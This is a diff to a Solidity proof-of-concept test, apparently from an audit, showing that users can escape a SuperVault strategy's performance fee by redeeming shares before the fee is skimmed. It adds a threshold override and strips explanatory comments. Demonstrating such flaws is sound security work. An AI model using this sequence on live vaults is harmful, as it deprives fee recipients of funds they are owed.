@@ -67,7 +67,7 @@ contract PreSkimRedeemFeeEscapePoC is Test {
                 minUpdateInterval: 5,
                 maxStaleness: 300,
                 feeConfig: ISuperVaultStrategy.FeeConfig({
-                    performanceFeeBps: 1_000, // 10%
+                    performanceFeeBps: 1_000,
                     managementFeeBps: 0,
                     recipient: manager
                 })
@@ -76,6 +76,12 @@ contract PreSkimRedeemFeeEscapePoC is Test {
 
         vault = SuperVault(vaultAddress);
         strategy = SuperVaultStrategy(payable(strategyAddress));
+
+        // The manager-controlled threshold permits a 100% PPS move in this test.
+        // This keeps the PoC focused on fee crystallisation rather than bypassing PPS validation.
+        vm.prank(manager);
+        aggregator.updateDeviationThreshold(address(strategy), 10_000);
+
         oracle = new ECDSAPPSOracle(address(governor), "SuperformOraclePPS", "1");
 
         address[] memory validators = new address[](2);
@@ -95,7 +101,6 @@ contract PreSkimRedeemFeeEscapePoC is Test {
         vault.deposit(100 ether, user);
         vm.stopPrank();
 
-        // 100 assets of genuine profit: PPS rises from 1.0 to 2.0.
         asset.mint(address(strategy), 100 ether);
         _updatePPS(2 ether);
 
@@ -135,7 +140,6 @@ contract PreSkimRedeemFeeEscapePoC is Test {
         vm.prank(manager);
         strategy.skimPerformanceFee();
 
-        // skimPerformanceFee returns early because totalSupply is now zero.
         assertEq(asset.balanceOf(manager), managerBefore, "no performance fee can be collected");
 
         vm.prank(user);
@@ -147,7 +151,6 @@ contract PreSkimRedeemFeeEscapePoC is Test {
     }
 
     function test_PoC_AccruedFeeShrinksWithEveryShareBurnedBeforeSkim() public {
-        // Redeem half of the position at gross PPS before crystallisation.
         vm.prank(user);
         vault.requestRedeem(50 ether, user, user);
 
@@ -166,8 +169,6 @@ contract PreSkimRedeemFeeEscapePoC is Test {
         strategy.skimPerformanceFee();
         uint256 collected = strategyBefore - asset.balanceOf(address(strategy));
 
-        // Only the remaining 50 shares are included: (2 - 1) * 50 * 10% = 5.
-        // The other 5 assets of accrued fees disappeared when the first 50 shares burned.
         assertEq(collected, 5 ether);
     }
 
